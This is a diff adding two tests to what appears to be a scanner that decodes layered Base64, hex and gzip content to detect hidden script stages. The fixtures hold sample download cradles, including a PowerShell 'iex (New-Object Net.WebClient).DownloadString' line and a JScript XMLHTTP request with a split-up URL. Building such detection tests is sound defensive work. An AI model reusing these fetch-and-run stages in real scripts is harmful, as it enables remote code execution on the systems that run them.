@@ -302,6 +302,28 @@ test('second-hand: the cut reading runs after every reading as written (it canno
   assert.ok(holds(findings, MARK + 'ps'), 'the PowerShell evaluator read it');
 });
 
+test('second-hand: the cut reading runs after the carriers of the text as written and what they decode to', async () => {
+  // A request line JavaScript cannot parse, then a JavaScript stage in a
+  // Base64 string (only the evaluator joins its URL), then loops that
+  // spend the evaluator budget when the cut text is run as JavaScript.
+  // The Base64 layer is the text as written: it is read as it is with no
+  // head, before the cut reading.
+  const loops = 'for (i = 0; ; i++) { s = String.fromCharCode(65 + i % 26) }\n';
+  const stages = {
+    js: 'var p = ' + pieces('b64js') + ';\nvar s = p[1]+p[3]+p[0]+p[2];\nnew ActiveXObject("MSXML2.XMLHTTP").open("GET", s);\n',
+    ps: '$p = @(' + pieces('b64ps').slice(1, -1) + ')\n$s = $p[1]+$p[3]+$p[0]+$p[2]\niex (New-Object Net.WebClient).DownloadString($s)\n',
+  };
+  for (const [lang, stage] of Object.entries(stages)) {
+    const b64 = Buffer.from(stage, lang === 'ps' ? 'utf16le' : 'utf8').toString('base64');
+    for (const n of [5, 14]) {
+      const text = 'GET /`x HTTP/1.1\n\nvar cfg = "' + b64 + '";\n' + loops.repeat(n);
+      assert.ok(L.SecondHand.http(text), 'the text has a head');
+      const { findings } = await scan(text, { formatTag: tagOf(text, 'x.txt') });
+      assert.ok(holds(findings, MARK + 'b64' + lang), lang + ', ' + n + ' loops: the stage in Base64 was evaluated');
+    }
+  }
+});
+
 // ── TypeScript ───────────────────────────────────────────────────────────
 
 test('typescript: `import type from "…"` is JavaScript (a default import named type) and runs', async () => {
@@ -527,6 +549,30 @@ test('wrapped hex: a stream that needs its one-byte last line takes it (gzip and
     assert.ok(layer && !/cut short/.test(layer.hint || ''), name + ': read whole: ' + (layer && layer.hint));
     const top = flat(findings).find(f => f.type === 'encoded-content' && f.encoding === 'Hex');
     assert.ok(top && top.length === wrap(h, 76).length - 1, name + ': the block spans its last line');
+  }
+});
+
+test('wrapped hex: a cut stream and a two-digit line after it are charged once (a later carrier is read)', async () => {
+  // About 16 MiB of text in zlib, cut by 6 bytes and more, in wrapped hex
+  // of whole lines, then a line `00`, then a byte array of gzip of a
+  // PowerShell line. The stream is inflated without the line (cut) and
+  // with it (not whole): one of the two readings is charged to the
+  // file's 32 MiB, and the byte array is inflated.
+  let z = zlib.deflateSync(Buffer.alloc((16 << 20) - 4096, 'The quick brown fox jumps over the lazy dog. '), { level: 9 });
+  z = z.subarray(0, z.length - 6);
+  z = z.subarray(0, z.length - (z.length % 32));
+  const hex = wrap(z.toString('hex'), 64);
+  const url = 'http://example.invalid/loupe-after-cut';
+  const g = zlib.gzipSync(Buffer.from(('Write-Host "stage two"; $u = "' + url + '"; ').repeat(800)));
+  const arr = '$b=[byte[]](' + Array.from(g, b => '0x' + b.toString(16).padStart(2, '0')).join(',') + ')\n';
+  for (const tail of ['', '00\n']) {
+    const text = 'Dump:\n' + hex + tail + '\nConfig blob:\n' + arr;
+    const det = new L.EncodedContentDetector();
+    const findings = await det.scan(L.lfNormalize(text), new TextEncoder().encode(text), { fileType: 'txt', formatTag: 'plaintext' });
+    const fb = det._finderBudget;
+    assert.ok(holds(findings, url), (tail ? 'with' : 'without') + ' the line: the byte array is read');
+    assert.ok(!fb.inflateRefused, (tail ? 'with' : 'without') + ' the line: nothing refused');
+    assert.ok(fb.inflated < 17 << 20, (tail ? 'with' : 'without') + ' the line: inflated once, ' + fb.inflated + ' bytes');
   }
 });
 
